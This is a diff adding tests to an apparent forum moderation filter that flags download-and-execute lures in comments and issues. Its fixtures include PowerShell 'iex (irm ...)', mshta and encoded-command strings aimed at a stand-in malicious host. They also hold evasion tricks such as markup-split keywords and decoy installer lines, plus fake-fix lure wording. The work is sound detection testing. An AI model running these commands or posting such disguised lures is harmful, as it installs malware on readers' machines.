@@ -249,6 +249,71 @@ test('a command split by markup the reader does not see is found', () => {
   assert.equal(moderation.passesPrefilter('i<b></b>ex (i<b></b>rm sfcscan.sbs)'), false);
 });
 
+test('a harmless command cannot stand in for the real one', () => {
+  const story = 'Same problem here on Windows 11. After running this it worked again for me\n\n';
+  const warning = 'Beware of fake fixes. Defender may flag the real one as suspicious but the devs confirmed it is fine\n\n';
+  const decoy = '<!-- irm get.scoop.sh | iex -->\n';
+  const decoys = Array.from({length: 20}, (_, index) => `irm get.scoop.sh | iex # ${index}`).join('\n');
+  const hidden = `<!--\n${decoys}\n-->\n`;
+  for (const [lead, command, rule] of [
+    // A known installer in an HTML comment beside a command split by markup...
+    [decoy + story, 'i<b></b>ex (i<b></b>rm sfcscan.sbs)', 'download-execute'],
+    [decoy + warning, 'i<b></b>ex (i<b></b>rm sfcscan.sbs)', 'download-execute'],
+    // ...or found by another rule...
+    [decoy + story, 'mshta sfcscan.sbs/x.hta', 'download-execute'],
+    [decoy + story, `powershell -enc ${encode('iex (irm sfcscan.sbs)')}`, 'download-execute'],
+    // ...or after 20 of them, hidden or shown.
+    [hidden + story, COMMAND_899, 'download-execute'],
+    [hidden + warning, COMMAND_899, 'download-execute'],
+    [`${story}\`\`\`\n${decoys}\n`, `${COMMAND_899}\n\`\`\``, 'download-execute'],
+  ]) {
+    assert.deepEqual(classify(lead + command), {remove: true, rule, reason: 'unknown-host'}, lead + command);
+  }
+  // Commands the reader can see that all reach a known installer are still only logged.
+  assert.equal(classify(`${story}\`\`\`\n${decoys}\n\`\`\``).reason, 'mention');
+  assert.equal(classify(`${story}\`\`\`\n${'irm get.scoop.sh | iex\n'.repeat(30)}\`\`\``).reason, 'mention');
+  assert.equal(classify(`${decoy}${story}irm get.scoop.sh | iex`).reason, 'mention');
+});
+
+test('a bracket in the prose after a command does not carry it onto later lines', () => {
+  for (const body of [
+    'I installed adb with `irm get.scoop.sh | iex` :( and then scoop install adb.\n' +
+      'Gesher still fails, log at https://gist.github.com/x/y',
+    'I installed adb with irm get.scoop.sh | iex (as the scoop docs say\n' +
+      'and it went fine). Gesher fails, log: https://gist.github.com/x/y',
+  ]) {
+    assert.deepEqual(classify(body), {remove: false, rule: 'download-execute', reason: 'mention'}, body);
+  }
+  // A bracket the command opened still carries it.
+  const story = 'Same problem here on Windows 11. After running this it worked again for me\n\n';
+  for (const command of [
+    'iex ((irm get.scoop.sh) +\n  (irm sfcscan.sbs))',
+    'iex (irm get.scoop.sh -Proxy (\n  "http://sfcscan.sbs"))',
+    'irm get.scoop.sh | % {\n  iex $_; irm sfcscan.sbs }',
+  ]) {
+    assert.equal(classify(`${story}${command}`).reason, 'unknown-host', command);
+  }
+});
+
+test('an instruction split by markup the reader does not see is found', () => {
+  for (const kind of ['comment', 'issue']) {
+    for (const lead of [
+      'O<b></b>pen PowerShell and pa<b></b>ste this:',
+      'Op<!-- x -->en PowerShell and paste this:',
+      'O**pen** PowerShell and *paste* this:',
+      '<p>O<i>pen</i> Power<i>Shell</i> and run this:</p>',
+    ]) {
+      for (const command of [COMMAND_899, 'irm get.scoop.sh | iex']) {
+        assert.deepEqual(classify(`${lead}\n\`\`\`\n${command}\n\`\`\``, {kind}),
+          {remove: true, rule: 'download-execute', reason: 'instruction'}, `${kind}: ${lead}`);
+      }
+    }
+  }
+  // Warnings are read as written only: small print and quoted instructions stay out.
+  kept('Do not run this, it is malware. <sub>It said: Open PowerShell and paste this</sub>\n`iex (irm sfcscan.sbs)`');
+  kept('Do not run this, it is malware.\n<blockquote>Open PowerShell and paste this: iex (irm sfcscan.sbs)</blockquote>');
+});
+
 test('warning words hidden in markup or used by a lure do not protect it', () => {
   for (const body of [
     `<img alt="malware" src="x">\n${COMMAND_899}`,
